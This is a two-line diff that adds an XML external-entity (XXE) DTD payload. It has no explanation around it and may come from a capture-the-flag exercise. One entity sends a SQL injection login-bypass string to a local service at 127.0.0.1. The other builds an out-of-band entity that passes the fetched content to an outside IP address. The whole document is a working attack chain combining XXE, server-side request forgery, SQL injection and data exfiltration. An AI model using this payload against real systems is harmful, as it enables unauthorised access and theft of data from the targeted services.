@@ -1,0 +1,2 @@
+<!ENTITY % info SYSTEM "http://127.0.0.1:5001/login?username=admin%22or%201=1;--&password=aaa">
+<!ENTITY % oob "<!ENTITY content SYSTEM 'http://34.101.135.218/?content=%info;'>">
